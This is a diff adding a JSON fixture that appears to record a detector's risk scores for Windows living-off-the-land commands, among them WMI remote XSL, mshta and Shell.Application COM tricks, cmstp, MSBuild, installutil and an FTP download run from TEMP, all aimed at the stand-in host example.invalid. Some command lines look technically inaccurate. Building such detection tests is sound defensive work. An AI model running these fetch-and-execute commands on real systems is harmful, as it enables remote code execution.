@@ -1,0 +1,144 @@
+[
+ {
+  "technique": "WMI remote moniker",
+  "command": "wmic os get /format:\"http://example.invalid/a.xsl\"",
+  "level": "high",
+  "score": 60,
+  "rules": [
+   "remote-style"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "mshta COM object",
+  "command": "$h=New-Object -ComObject MSSharedWebBrowser.1;$h.Navigate(\"http://example.invalid/a.hta\");$h.ExecWB(6,2)",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Shell.Application COM",
+  "command": "(New-Object -ComObject Shell.Application).NameSpace(\"http://example.invalid/a.txt\").Self.Invoke()",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Excel DDE link",
+  "command": "start winexcel \"http://example.invalid\\a.xls\" !0\\A1",
+  "level": "low",
+  "score": 0,
+  "rules": [],
+  "before": "low"
+ },
+ {
+  "technique": "WinSCP COM session",
+  "command": "$s=New-Object -ComObject WinSCP.Session;$s.Open(\"http://example.invalid\");$s.SynchronizeDirectories(2,\"\\\",\"\\\")",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "FTP GET via PSDrive",
+  "command": "$d=New-Object System.Net.WebClient;$d.DownloadFile(\"ftp://example.invalid/a.txt\",\"$env:TEMP\\a.txt\");& \"$env:TEMP\\a.txt\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "fetch-run",
+   "net-code",
+   "fetch-then-open"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "MSBuild inline task",
+  "command": "msbuild -nologo -t:a -p:a=\"http://example.invalid\\a.proj\"",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "cmstp install profile",
+  "command": "cmstp /s /n a /u http://example.invalid\\a.inf",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "esentutl copy from URL",
+  "command": "esentutl /p http://example.invalid\\a.mdb /o /d",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "IE exec cache open",
+  "command": "ieexec32.exe http://example.invalid\\a.htm",
+  "level": "medium",
+  "score": 30,
+  "rules": [
+   "unusual-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "ms-appinstaller protocol",
+  "command": "start ms-appinstaller:?source=http://example.invalid\\a.appinstaller",
+  "level": "high",
+  "score": 75,
+  "rules": [
+   "proxy-run",
+   "odd-link"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "presentationhost remote xaml",
+  "command": "presentationhost.exe http://example.invalid\\a.xaml",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "desktopimgdownldr fetch",
+  "command": "desktopimgdownldr /url:http://example.invalid\\a.png /lockscreenname a",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "installutil remote assembly",
+  "command": "installutil.exe http://example.invalid\\a.dll",
+  "level": "medium",
+  "score": 40,
+  "rules": [
+   "odd-fetch"
+  ],
+  "before": "low"
+ }
+]
